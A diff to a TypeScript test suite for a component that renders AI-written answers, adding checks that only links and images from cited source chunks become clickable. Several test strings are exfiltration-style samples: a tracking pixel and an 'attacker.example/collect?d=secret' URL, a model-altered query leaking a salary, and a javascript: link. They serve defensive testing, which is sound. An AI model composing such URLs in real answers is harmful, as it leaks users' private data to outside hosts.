@@ -34,24 +34,52 @@ describe('AnswerMarkdown', () => {
     expect((window as { pwned?: number }).pwned).toBeUndefined();
   });
 
-  it('does not load images: they become a link to their address', () => {
+  it('does not load images: one from a cited chunk becomes a link, any other stays text', () => {
     const answer = renderAnswer(
-      '![tracker](https://evil.example/pixel.png?leak=secret) and ![x](data:image/png;base64,AAAA)',
+      '![chart](https://intranet.example.com/chart.png) ' +
+        '![tracker](https://evil.example/pixel.png?leak=secret) and ![x](data:image/png;base64,AAAA)',
+      [{ ...CITATION, links: ['https://intranet.example.com/chart.png'] }],
     );
     expect(answer.querySelector('img')).toBeNull();
-    const link = within(answer).getByRole('link', { name: '[Image: tracker]' });
-    expect(link).toHaveAttribute('href', 'https://evil.example/pixel.png?leak=secret');
+    const link = within(answer).getByRole('link', { name: '[Image: chart]' });
+    expect(link).toHaveAttribute('href', 'https://intranet.example.com/chart.png');
     expect(link).toHaveAttribute('rel', 'noopener noreferrer nofollow');
+    // Not in a cited chunk: neither loaded nor linked (audit SEC-05).
+    expect(answer).toHaveTextContent('[Image: tracker] (evil.example, not from a cited source)');
+    expect(answer.querySelector('a[href*="evil"]')).toBeNull();
     // A data: image is neither loaded nor linked.
     expect(within(answer).getByText('[Image: x]').closest('a')).toBeNull();
   });
 
-  it('opens links in a new tab without a referrer and shows their domain', () => {
-    const answer = renderAnswer('See [the policy](https://intranet.example.com/policy).');
+  it('opens a link from a cited chunk in a new tab without a referrer and shows its domain', () => {
+    const answer = renderAnswer('See [the policy](https://intranet.example.com/policy).', [
+      { ...CITATION, links: ['https://intranet.example.com/policy'] },
+    ]);
     const link = within(answer).getByRole('link', { name: 'the policy' });
     expect(link).toHaveAttribute('target', '_blank');
     expect(link).toHaveAttribute('rel', 'noopener noreferrer nofollow');
     expect(within(answer).getByText('(intranet.example.com)')).toBeInTheDocument();
+  });
+
+  it('keeps an address the model composed as text, so a click cannot carry data out', () => {
+    const answer = renderAnswer(
+      'Details: [the policy](https://intranet.example.com/policy?q=salary+of+Anna) ' +
+        'and https://attacker.example/collect?d=secret and [old](https://old.example/doc)',
+      [{ ...CITATION, links: ['https://intranet.example.com/policy'] }],
+    );
+    // A changed query, an address in no chunk, and citations without links (before revision 0025).
+    expect(answer.querySelectorAll('a')).toHaveLength(0);
+    expect(answer).toHaveTextContent('the policy (intranet.example.com, not from a cited source)');
+    expect(within(answer).getByText('(intranet.example.com, not from a cited source)')).toBeInTheDocument();
+    expect(within(answer).getByText('(attacker.example, not from a cited source)')).toBeInTheDocument();
+  });
+
+  it('accepts only links of the citations of this answer', () => {
+    const answer = renderAnswer('[a](https://a.example/x) [b](https://b.example/y)', [
+      { ...CITATION, links: ['https://a.example/x', 'not a url', 'javascript:alert(1)'] },
+    ]);
+    expect(within(answer).getByRole('link', { name: 'a' })).toHaveAttribute('href', 'https://a.example/x');
+    expect(within(answer).queryByRole('link', { name: 'b' })).toBeNull();
   });
 
   it('keeps javascript:, data: and other non-web links as plain text', () => {
@@ -85,7 +113,7 @@ describe('AnswerMarkdown', () => {
 
   it('does not let a forged citation link reach another address', () => {
     const answer = renderAnswer('[c1](https://evil.example) and [x](#citation-c1)', [
-      { ...CITATION, document_id: '../../admin' },
+      { ...CITATION, document_id: '../../admin', links: ['https://evil.example'] },
     ]);
     // A citation with invalid IDs gets no viewer link; a Markdown link keeps its real (external) address.
     expect(within(answer).getByRole('link', { name: 'c1' })).toHaveAttribute('href', 'https://evil.example/');
